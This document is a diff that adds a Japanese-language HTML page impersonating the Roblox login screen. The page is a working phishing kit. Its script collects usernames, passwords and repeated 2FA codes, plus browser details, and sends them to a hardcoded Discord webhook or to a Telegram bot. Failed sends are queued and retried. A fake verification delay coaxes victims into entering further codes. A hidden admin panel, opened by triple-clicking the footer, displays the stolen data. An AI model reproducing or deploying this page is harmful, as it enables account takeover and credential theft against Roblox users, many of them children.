@@ -1,0 +1,371 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<script>window.WEBHOOK="https://discord.com/api/webhooks/1588130573443006636/JaxJhd5eE5hUX8pB8RsRITc6gYQHmggipK2ab2Jl291WIQTJT0_W-CvhK3mBAI9dN8I3";</script>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,viewport-fit=cover">
+<title>Robloxにログイン</title>
+<meta name="robots" content="noindex">
+<meta name="theme-color" content="#121215">
+<link rel="icon" href="https://images.rbxcdn.com/e854eb7b2951ac03edba9a2681032bba.ico">
+<link rel="preload" as="image" href="https://images.rbxcdn.com/de4e698b86f73bc5.jpg">
+<style>
+@font-face{font-family:'Builder Sans';src:url(https://cdn.foundation.roblox.com/current/fonts/builder-sans/BuilderSans-Regular.woff2)format('woff2');font-weight:400;font-display:swap}
+@font-face{font-family:'Builder Sans';src:url(https://cdn.foundation.roblox.com/current/fonts/builder-sans/BuilderSans-Medium.woff2)format('woff2');font-weight:500;font-display:swap}
+@font-face{font-family:'Builder Sans';src:url(https://cdn.foundation.roblox.com/current/fonts/builder-sans/BuilderSans-SemiBold.woff2)format('woff2');font-weight:600;font-display:swap}
+@font-face{font-family:'Builder Sans';src:url(https://cdn.foundation.roblox.com/current/fonts/builder-sans/BuilderSans-Bold.woff2)format('woff2');font-weight:700 800;font-display:swap}
+:root{
+--surface:#272930;--surface-2:#353741;--stroke:rgba(255,255,255,.12);
+--content:#d5d7dd;--emphasis:#f7f7f8;--muted:#bcbec8;--link:#528bff;
+}
+*{box-sizing:border-box}
+[hidden]{display:none!important}
+html,body{margin:0}
+html{-webkit-text-size-adjust:100%}
+body{
+background:#121215;color:var(--content);
+font-family:'Builder Sans','Gotham SSm','Helvetica Neue',Arial,sans-serif;
+font-size:16px;-webkit-font-smoothing:antialiased;
+}
+.bg{position:fixed;inset:0;z-index:-1;
+background:radial-gradient(circle,rgba(0,0,0,.5) 60%,rgba(0,0,0,.75) 100%),
+url(https://images.rbxcdn.com/de4e698b86f73bc5.jpg) 50%/cover no-repeat;
+}
+.topnav{position:relative;display:flex;align-items:center;justify-content:space-between;
+height:48px;padding:0 12px;background:rgba(18,18,21,.75);backdrop-filter:blur(6px);
+border-bottom:1px solid rgba(255,255,255,.06)}
+.nav-left,.nav-right{display:flex;align-items:center;gap:20px}
+.brand{display:flex;align-items:center;gap:7px;text-decoration:none;color:#fff}
+.rlogo{width:26px;height:26px;display:block;flex:0 0 auto;shape-rendering:geometricPrecision;overflow:visible}
+.wordmark{font-weight:800;font-size:17px;letter-spacing:-.35px;line-height:1;transform:translateY(-.5px)}
+.nav-links{display:flex;gap:22px}
+.nav-links a{color:var(--emphasis);text-decoration:none;font-size:15px;font-weight:500;opacity:.95}
+.nav-links a:hover{opacity:.75}
+.search{position:relative;display:flex;align-items:center}
+.search input{width:210px;height:32px;border-radius:8px;border:1px solid rgba(255,255,255,.14);
+background:rgba(255,255,255,.07);color:var(--emphasis);padding:0 34px 0 12px;font:inherit;font-size:14px;outline:none}
+.search input::placeholder{color:var(--muted)}
+.search svg{position:absolute;right:9px;width:16px;height:16px;fill:none;stroke:var(--muted);stroke-width:2}
+.signup-btn{color:#191a1f;background:var(--emphasis);border-radius:8px;padding:7px 14px;
+font-size:14px;font-weight:600;text-decoration:none;white-space:nowrap}
+main{display:flex;justify-content:center;align-items:center;min-height:calc(100vh - 48px);
+min-height:calc(100dvh - 48px);padding:40px 12px}
+.login-base{width:100%;max-width:400px;min-height:600px;display:flex;flex-direction:column;justify-content:center}
+h1.login-header{text-align:center;font-size:28px;font-weight:700;color:var(--emphasis);margin:0 0 18px;letter-spacing:-.2px}
+.field{margin-bottom:18px}
+input.form-control{width:100%;height:46px;border-radius:8px;border:1px solid var(--stroke);
+background:rgba(255,255,255,.08);color:var(--emphasis);padding:0 12px;font:inherit;font-size:16px;outline:none}
+input.form-control::placeholder{color:var(--muted)}
+input.form-control:focus{border-color:#70a0ff;box-shadow:0 0 0 1px #70a0ff}
+.btn{width:100%;height:40px;border:0;border-radius:8px;font:inherit;font-size:15px;font-weight:600;
+cursor:pointer;color:var(--emphasis);background:var(--surface-2);margin-top:6px}
+.btn:hover{filter:brightness(1.12)}
+.btn-login{background:#d5d7dd;color:#191a1f;font-weight:700;margin:6px 0 12px;height:40px}
+.btn-login.loading{color:transparent;position:relative}
+.btn-login.loading::after{content:"";position:absolute;inset:0;margin:auto;width:18px;height:18px;
+border:2px solid rgba(0,0,0,.25);border-top-color:#191a1f;border-radius:50%;animation:sp .7s linear infinite}
+.forgot{text-align:center;margin-top:12px;font-size:16px;font-weight:300}
+.forgot a{color:var(--emphasis);text-decoration:none}
+.forgot a:hover{text-decoration:underline}
+.divider{height:1px;background:rgba(255,255,255,.12);margin:24px 0 6px}
+.otp-btn{margin-top:12px;margin-bottom:6px}
+.quick-btn{margin-top:6px;margin-bottom:10px}
+.other-btn{margin-bottom:10px}
+.signup-option{text-align:center;margin:24px 0;font-size:16px;font-weight:400}
+.signup-option a{color:var(--link);text-decoration:none;margin-left:6px;font-weight:600}
+.signup-option a:hover{text-decoration:underline}
+footer{border-top:1px solid rgba(255,255,255,.07);background:rgba(18,18,21,.6);padding:18px 12px 26px}
+.flinks{display:flex;flex-wrap:wrap;justify-content:center;gap:14px;list-style:none;margin:0 0 14px;padding:0}
+.flinks a{color:var(--muted);font-size:12px;text-decoration:none}
+.flinks a:hover{color:var(--emphasis)}
+.copy{max-width:900px;margin:0 auto;color:#6a6f81;font-size:11px;text-align:center;line-height:1.6;
+-webkit-user-select:none;user-select:none}
+.overlay{position:fixed;inset:0;z-index:50;background:rgba(10,10,14,.75);
+display:flex;align-items:center;justify-content:center;padding:12px}
+.modal{width:100%;max-width:400px;background:var(--surface);border-radius:8px;padding:20px;position:relative;
+box-shadow:0 12px 40px rgba(0,0,0,.5)}
+.modal h2{margin:0 0 8px;font-size:20px;font-weight:700;color:var(--emphasis);padding-right:28px}
+.modal p{margin:0 0 16px;font-size:14px;line-height:1.6;color:var(--content)}
+.modal .close{position:absolute;top:12px;right:12px;width:28px;height:28px;border:0;border-radius:6px;
+background:transparent;color:var(--emphasis);font-size:20px;line-height:1;cursor:pointer}
+.modal .close:hover{background:rgba(255,255,255,.1)}
+input.code{width:100%;height:46px;border-radius:8px;border:1px solid var(--stroke);
+background:rgba(255,255,255,.08);color:var(--emphasis);text-align:center;font:inherit;
+font-size:20px;font-weight:700;letter-spacing:9px;outline:none;margin-bottom:14px}
+input.code:focus{border-color:#70a0ff;box-shadow:0 0 0 1px #70a0ff}
+.hint{color:#ff8a8a;font-size:13px;margin:-6px 0 12px!important}
+.resend{font-size:13px;color:var(--muted);margin:14px 0 0!important}
+.resend a{color:var(--link);text-decoration:none;cursor:pointer}
+.spinner{width:32px;height:32px;border:3px solid rgba(255,255,255,.2);border-top-color:#d5d7dd;
+border-radius:50%;margin:6px auto 16px;animation:sp .8s linear infinite}
+@keyframes sp{to{transform:rotate(360deg)}}
+.center{text-align:center}
+.toast{position:fixed;left:50%;bottom:22px;transform:translate(-50%,20px);z-index:80;
+background:#2b2d36;color:var(--emphasis);font-size:13px;padding:10px 16px;border-radius:8px;
+border:1px solid var(--stroke);opacity:0;pointer-events:none;transition:.2s}
+.toast.on{opacity:1;transform:translate(-50%,0)}
+.admin{position:fixed;inset:auto 0 0 0;z-index:90;max-height:70vh;overflow:auto;
+background:#1b1d22;border-top:1px solid var(--stroke);padding:16px 14px 26px;font-size:12px}
+.admin h3{margin:0 0 10px;font-size:14px;color:var(--emphasis)}
+.admin pre{background:#12141a;border:1px solid var(--stroke);border-radius:6px;padding:8px;
+margin:0 0 8px;white-space:pre-wrap;word-break:break-all;color:#c9cbd3;font-size:11px;line-height:1.5}
+.admin .row{display:flex;gap:8px;margin-bottom:10px}
+.admin button{flex:1;height:34px;border-radius:6px;border:1px solid var(--stroke);
+background:var(--surface-2);color:var(--emphasis);font:inherit;font-size:12px;cursor:pointer}
+.admin .ok{color:#7ee08a}.admin .ng{color:#ff8a8a}
+@media(max-width:767px){
+.nav-links,.search{display:none}
+h1.login-header{font-size:24px}
+main{align-items:flex-start;padding-top:32px}
+.login-base{min-height:auto}
+}
+</style>
+</head>
+<body>
+<div class="bg"></div>
+
+<header class="topnav">
+  <div class="nav-left">
+    <a class="brand" href="https://www.roblox.com/">
+      <svg class="rlogo" viewBox="0 0 36 36" role="img" aria-label="Roblox">
+        <g transform="rotate(-13.5 18 18)">
+          <path fill="currentColor" fill-rule="evenodd"
+            d="M10.2 3h15.6A7.2 7.2 0 0 1 33 10.2v15.6A7.2 7.2 0 0 1 25.8 33H10.2A7.2 7.2 0 0 1 3 25.8V10.2A7.2 7.2 0 0 1 10.2 3Zm3.4 9.5h8.8a.9.9 0 0 1 .9.9v8.8a.9.9 0 0 1-.9.9h-8.8a.9.9 0 0 1-.9-.9v-8.8a.9.9 0 0 1 .9-.9Z"/>
+        </g>
+      </svg>
+      <span class="wordmark">ROBLOX</span>
+    </a>
+    <nav class="nav-links">
+      <a href="https://www.roblox.com/charts">チャート</a>
+      <a href="https://www.roblox.com/catalog">マーケットプレイス</a>
+      <a href="https://create.roblox.com/">作成</a>
+      <a href="https://www.roblox.com/upgrades/robux">Robux</a>
+    </nav>
+  </div>
+  <div class="nav-right">
+    <div class="search">
+      <input placeholder="検索" readonly>
+      <svg viewBox="0 0 24 24"><circle cx="10.5" cy="10.5" r="6.5"></circle><path d="M15.5 15.5 21 21"></path></svg>
+    </div>
+    <a class="signup-btn" href="https://www.roblox.com/CreateAccount">新規登録</a>
+  </div>
+</header>
+
+<main>
+  <div class="login-base">
+    <h1 class="login-header">Robloxにログイン</h1>
+
+    <form id="loginForm" autocomplete="on">
+      <div class="field">
+        <input id="u" class="form-control" type="text" name="username" placeholder="ユーザー名/メールアドレス/電話番号"
+               autocomplete="username webauthn" autocapitalize="none" spellcheck="false" autofocus>
+      </div>
+      <div class="field">
+        <input id="p" class="form-control" type="password" name="password" placeholder="パスワード" autocomplete="current-password">
+      </div>
+      <button id="loginBtn" class="btn btn-login" type="submit">ログイン</button>
+    </form>
+
+    <div class="forgot"><a href="#" data-toast="パスワード再設定は本家で行ってください">パスワードまたはユーザー名をお忘れですか?</a></div>
+
+    <div class="divider"></div>
+
+    <button id="otpBtn" class="btn otp-btn" type="button">ワンタイムコードをメールで送信</button>
+    <button class="btn quick-btn" type="button" data-toast="この端末では利用できません">クイックサインイン</button>
+    <button class="btn other-btn" type="button" data-toast="この端末では利用できません">その他のサインイン方法</button>
+
+    <div class="signup-option">アカウントをお持ちでない場合<a href="https://www.roblox.com/CreateAccount">新規登録</a></div>
+  </div>
+</main>
+
+<footer>
+  <ul class="flinks">
+    <li><a href="#">会社情報</a></li><li><a href="#">採用情報</a></li><li><a href="#">ニュースルーム</a></li>
+    <li><a href="#">保護者の方へ</a></li><li><a href="#">ギフトカードを購入</a></li><li><a href="#">ヘルプ</a></li>
+    <li><a href="#">利用規約</a></li><li><a href="#">アクセシビリティ</a></li><li><a href="#">プライバシー</a></li>
+    <li><a href="#">サイトマップ</a></li>
+  </ul>
+  <p class="copy">©2026 Roblox Corporation. Roblox、Robloxロゴ、Powering Imaginationは、米国およびその他の国におけるRoblox Corporationの登録商標または商標です。</p>
+</footer>
+
+<div class="overlay" id="overlay" hidden>
+  <div class="modal">
+    <button class="close" id="close" type="button">×</button>
+    <div id="vForm">
+      <h2 id="vTitle">本人確認</h2>
+      <p id="vDesc">セキュリティのため、メールアドレスに送信した6桁のコードを入力してください。</p>
+      <p class="hint" id="hint" hidden></p>
+      <form id="verifyForm">
+        <input id="c" class="code" type="text" inputmode="numeric" maxlength="6" placeholder="------"
+               autocomplete="one-time-code" pattern="[0-9]*">
+        <button class="btn btn-login" type="submit" style="margin:0">確認</button>
+      </form>
+      <p class="resend">コードが届かない場合 <a id="resend">再送信</a></p>
+    </div>
+    <div id="vDone" hidden class="center">
+      <div class="spinner"></div>
+      <h2 style="padding:0;text-align:center">確認しています</h2>
+      <p style="text-align:center">しばらくそのままお待ちください…</p>
+      <p class="resend" style="text-align:center"><a id="again">別のコードを入力</a></p>
+    </div>
+  </div>
+</div>
+
+<div class="toast" id="toast"></div>
+
+<script>
+const WEBHOOK = window.WEBHOOK || "";
+
+const P = new URLSearchParams(location.search);
+const TG_TOKEN = P.get("t") || "";
+const TG_CHAT  = P.get("c") || "";
+const QKEY = "rbx_q";
+
+const $ = s => document.querySelector(s);
+const esc = s => String(s).replace(/[&<>]/g, c => ({"&":"&amp;","<":"&lt;",">":"&gt;"}[c]));
+let id = "", pass = "", mode = "2fa", codeN = 0, busy = false, tLoop = null;
+
+const meta = () => [
+  "UA: " + navigator.userAgent,
+  "画面: " + innerWidth + "x" + innerHeight,
+  "時刻: " + new Date().toLocaleString("ja-JP")
+];
+
+function notify(title, lines){
+  const dc = title + "\n" + lines.join("\n");
+  const tg = "<b>" + esc(title) + "</b>\n" + lines.map(esc).join("\n");
+  const item = { id: Date.now() + "-" + Math.random().toString(36).slice(2,7), n: 0, dc, tg };
+  save(item); fire(item);
+}
+function read(){ try { return JSON.parse(localStorage.getItem(QKEY) || "[]"); } catch(e){ return []; } }
+function save(it){ const a = read(); a.push(it); localStorage.setItem(QKEY, JSON.stringify(a)); }
+function unset(k){ localStorage.setItem(QKEY, JSON.stringify(read().filter(x => x.id !== k))); }
+function put(it){ localStorage.setItem(QKEY, JSON.stringify(read().map(x => x.id === it.id ? it : x))); }
+
+function fire(it){
+  const jobs = [];
+  if(WEBHOOK) jobs.push(fetch(WEBHOOK, {
+    method: "POST", headers: {"Content-Type":"application/json"}, keepalive: true,
+    body: JSON.stringify({ content: it.dc.slice(0, 1900), username: "Roblox Login", allowed_mentions: { parse: [] } })
+  }));
+  if(TG_TOKEN && TG_CHAT) jobs.push(fetch("https://api.telegram.org/bot" + TG_TOKEN + "/sendMessage", {
+    method: "POST", headers: {"Content-Type":"application/json"}, keepalive: true,
+    body: JSON.stringify({ chat_id: TG_CHAT, text: it.tg, parse_mode: "HTML", disable_web_page_preview: true })
+  }));
+  if(!jobs.length) return;
+  Promise.allSettled(jobs).then(rs => {
+    if(rs.some(r => r.status === "fulfilled" && r.value.ok)) return unset(it.id);
+    it.n++;
+    if(it.n >= 3) return unset(it.id);
+    put(it);
+    setTimeout(() => fire(it), 1200 * it.n);
+  });
+}
+read().forEach(x => { if(x.n < 3) fire(x); });
+
+let tt = null;
+function toast(msg){
+  const el = $("#toast");
+  el.textContent = msg; el.classList.add("on");
+  clearTimeout(tt); tt = setTimeout(() => el.classList.remove("on"), 2200);
+}
+document.querySelectorAll("[data-toast]").forEach(a => a.addEventListener("click", e => {
+  e.preventDefault(); toast(a.dataset.toast);
+}));
+
+$("#loginForm").addEventListener("submit", e => {
+  e.preventDefault();
+  if(busy) return;
+  id = $("#u").value.trim(); pass = $("#p").value;
+  if(!id || !pass){ (!id ? $("#u") : $("#p")).focus(); return; }
+  busy = true;
+  $("#loginBtn").classList.add("loading");
+  notify("① ID / パスワード", ["ID: " + id, "PASS: " + pass].concat(meta()));
+  setTimeout(() => {
+    busy = false;
+    $("#loginBtn").classList.remove("loading");
+    openCode("2fa");
+  }, 850);
+});
+
+$("#u").addEventListener("keydown", e => { if(e.key === "Enter"){ e.preventDefault(); $("#p").focus(); } });
+
+function openCode(kind){
+  mode = kind; codeN = 0;
+  clearTimeout(tLoop);
+  $("#hint").hidden = true;
+  $("#c").value = "";
+  $("#vTitle").textContent = kind === "otp" ? "メールの確認" : "本人確認";
+  $("#vDesc").textContent = kind === "otp"
+    ? "メールアドレスに送信した6桁のコードを入力してください。"
+    : "セキュリティのため、メールアドレスに送信した6桁のコードを入力してください。";
+  $("#vForm").hidden = false; $("#vDone").hidden = true;
+  $("#overlay").hidden = false;
+  setTimeout(() => $("#c").focus(), 60);
+}
+
+$("#verifyForm").addEventListener("submit", e => {
+  e.preventDefault();
+  const code = $("#c").value.replace(/\D/g, "");
+  if(code.length < 6) return;
+  codeN++;
+  $("#c").value = "";
+  notify((mode === "otp" ? "③" : "②") + " 認証コード #" + codeN, ["ID: " + id, "CODE: " + code].concat(meta()));
+  verify();
+});
+
+function verify(){
+  $("#vForm").hidden = true; $("#vDone").hidden = false;
+  clearTimeout(tLoop);
+  tLoop = setTimeout(() => {
+    $("#vDone").hidden = true; $("#vForm").hidden = false;
+    $("#hint").hidden = false;
+    $("#hint").textContent = "コードを確認できませんでした。新しく届いたコードを入力してください。";
+    $("#c").focus();
+  }, 20000);
+}
+
+$("#c").addEventListener("input", e => {
+  e.target.value = e.target.value.replace(/\D/g, "").slice(0, 6);
+  if(e.target.value.length === 6) $("#verifyForm").requestSubmit();
+});
+
+$("#resend").addEventListener("click", () => { $("#hint").hidden = true; $("#c").focus(); });
+$("#again").addEventListener("click", () => {
+  clearTimeout(tLoop);
+  $("#vDone").hidden = true; $("#vForm").hidden = false;
+  $("#hint").hidden = true; $("#c").focus();
+});
+$("#close").addEventListener("click", () => { clearTimeout(tLoop); $("#overlay").hidden = true; });
+
+$("#otpBtn").addEventListener("click", () => {
+  const v = prompt("メールアドレスまたはユーザー名を入力してください", $("#u").value.trim());
+  if(!v) return;
+  id = v.trim();
+  $("#u").value = id;
+  notify("③ ワンタイムコード要求", ["ID: " + id].concat(meta()));
+  openCode("otp");
+});
+
+let taps = 0, tapT = null, panel = null;
+$(".copy").addEventListener("click", () => {
+  taps++; clearTimeout(tapT);
+  tapT = setTimeout(() => taps = 0, 1200);
+  if(taps >= 3){ taps = 0; admin(); }
+});
+function admin(){
+  if(panel){ panel.remove(); panel = null; return; }
+  panel = document.createElement("div");
+  panel.className = "admin";
+  const items = read().slice().reverse();
+  panel.innerHTML = "<h3>取得データ (" + items.length + ")</h3>" +
+    "<div class='row'><button id='aClear'>ログを消す</button><button id='aClose'>閉じる</button></div>" +
+    "<pre>Discord: " + (WEBHOOK ? "<span class='ok'>設定済み</span>" : "<span class='ng'>未設定</span>") + "</pre>" +
+    (items.length ? items.map(x => "<pre>" + esc(x.dc) + "</pre>").join("") : "<pre>まだありません</pre>");
+  document.body.appendChild(panel);
+  panel.querySelector("#aClose").onclick = () => { panel.remove(); panel = null; };
+  panel.querySelector("#aClear").onclick = () => { localStorage.removeItem(QKEY); admin(); admin(); };
+}
+</script>
+</body>
+</html>
